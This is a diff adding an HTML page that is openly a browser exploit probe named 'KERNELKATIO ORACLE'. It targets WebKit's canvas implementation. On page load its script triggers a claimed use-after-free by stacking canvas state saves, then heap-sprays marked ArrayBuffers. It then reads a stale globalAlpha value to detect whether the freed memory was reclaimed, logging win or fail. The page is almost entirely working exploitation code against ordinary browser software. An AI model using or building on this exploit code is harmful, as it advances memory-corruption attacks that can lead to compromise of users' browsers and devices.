@@ -1,0 +1,77 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>KERNELKATIO - GITHUB DELIVERY</title>
+    <style>
+        body { background-color: #000; color: #0f0; font-family: monospace; padding: 20px; }
+        h1 { font-size: 24px; }
+        .log { margin-top: 20px; border: 1px solid #0f0; padding: 10px; min-height: 200px; }
+        .win { color: #00ff00; font-weight: bold; font-size: 1.2em; }
+        .fail { color: #ff0000; font-weight: bold; font-size: 1.2em; }
+    </style>
+</head>
+<body>
+    <h1>KERNELKATIO ORACLE (DAZ-Safe)</h1>
+    <div id="status">Initiating WebKit Heap Groom...</div>
+    <div id="log" class="log"></div>
+
+    <script>
+        // COPYRIGHT (C) 2026 KERNELKATIO
+        function log(msg, isWin = false) {
+            let logDiv = document.getElementById('log');
+            let p = document.createElement('p');
+            p.innerText = "[+] " + msg;
+            if (isWin) p.className = 'win';
+            logDiv.appendChild(p);
+            document.getElementById('status').innerText = msg;
+        }
+
+        function triggerOracle() {
+            try {
+                log("Creating Canvas Object...");
+                let canvas = document.createElement('canvas');
+                let ctx = canvas.getContext('2d');
+
+                log("Triggering UAF (State Stack Overflow)...");
+                for (let i = 0; i < 11; i++) { 
+                    ctx.save(); 
+                }
+                
+                log("Spraying FOREIGN (ArrayBuffer) with DAZ-Safe Marker (11.110011)...");
+                let spray = [];
+                let marker = 11.110011; 
+                
+                for (let i = 0; i < 200; i++) {
+                    let ab = new ArrayBuffer(728); 
+                    let view = new Uint32Array(ab); 
+                    
+                    let f64 = new Float64Array(1);
+                    f64[0] = marker;
+                    let u32 = new Uint32Array(f64.buffer);
+                    
+                    for (let j = 0; j < view.length; j += 2) {
+                        view[j] = u32[0]; 
+                        view[j+1] = u32[1];
+                    }
+                    spray.push(ab);
+                }
+                
+                log("[ORACLE] Spray complete. Checking typed channel...");
+                let stale = ctx.globalAlpha; 
+                
+                if (Math.abs(stale - marker) < 0.0001) {
+                    log(`[ORACLE-WIN] Foreign reclaim detected! Value: ${stale}`, true);
+                } else {
+                    log(`[ORACLE-FAIL] Still reading default (${stale}). Reclaim blocked or misaligned.`, true);
+                }
+
+            } catch (e) { 
+                log("[-] ERROR: " + e.message); 
+            }
+        }
+        
+        setTimeout(triggerOracle, 1000);
+    </script>
+</body>
+</html>
